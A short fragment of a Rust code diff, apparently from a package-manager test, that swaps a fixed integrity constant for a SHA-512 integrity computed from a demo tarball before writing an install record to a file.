-        "integrity": HELLO_INTEGRITY,
+        "integrity": sha512_integrity(&demo_tarball("demo", "1.2.3", &serde_json::json!({}))),
         "installedAt": 0
     });
     std::fs::write(
